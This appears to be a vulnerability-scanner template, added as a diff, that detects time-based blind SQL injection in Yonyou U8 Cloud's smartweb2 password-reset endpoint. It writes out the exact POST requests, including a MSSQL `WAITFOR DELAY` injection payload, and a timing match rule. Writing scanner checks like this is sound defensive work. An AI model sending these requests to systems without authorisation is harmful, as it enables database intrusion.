@@ -1,0 +1,81 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2900
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /hrss/dorado/smartweb2.RPC.d?__rpc=true
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: __type=updateData&__viewInstanceId=nc.bs.hrss.login.ResetPassword~nc.bs.hrss.login.ResetPasswordViewModel&__xml=<rpc transaction="10" method="resetPwd"><def><dataset type="Custom" id="dsResetPwd"><f name="user"></f><f name="ID"></f></dataset></def><data><rs dataset="dsResetPwd"><r id="10009" state="insert"><n><v>1';0--</v><v>11111111111111111111</v></n></r></rs></data><vps><p name="__profileKeys">findPwd%3B15b021628b8411d33569071324dc1b37</p></vps></rpc>&1700109885028
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /hrss/dorado/smartweb2.RPC.d?__rpc=true
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: __type=updateData&__viewInstanceId=nc.bs.hrss.login.ResetPassword~nc.bs.hrss.login.ResetPasswordViewModel&__xml=<rpc transaction="10" method="resetPwd"><def><dataset type="Custom" id="dsResetPwd"><f name="user"></f><f name="ID"></f></dataset></def><data><rs dataset="dsResetPwd"><r id="10009" state="insert"><n><v>1';WAITFOR DELAY '0:0:6'--</v><v>11111111111111111111</v></n></r></rs></data><vps><p name="__profileKeys">findPwd%3B15b021628b8411d33569071324dc1b37</p></vps></rpc>&1700109885028
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 5000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - yonyou
+Tags:
+  - sqli
+  - info-leak
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U8 Cloud smartweb2存在SQL注入漏洞
+    Description: |-
+      用友U8 Cloud是用友公司推出的企业上云数字化平台，为成长型和创新型企业提供全面的云ERP解决方案。然而，该平台中存在一个安全漏洞，涉及smartweb2接口对用户输入参数缺乏有效过滤，可能导致SQL注入攻击。攻击者可通过此漏洞未经授权地访问数据库，造成潜在的信息泄露风险。建议尽快修复漏洞，强化输入验证，提升系统安全性。
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MSSQL WAITFOR 延时 6 秒；注入趟耗时 ≥ 基线 + 5000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app.name="用友 U8 Cloud" - 登录页面
+  en:
+    Name: Yonyou SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MSSQL WAITFOR delay of 6 s; >= baseline + 5000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/vaycvrn8dchgb0ql
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
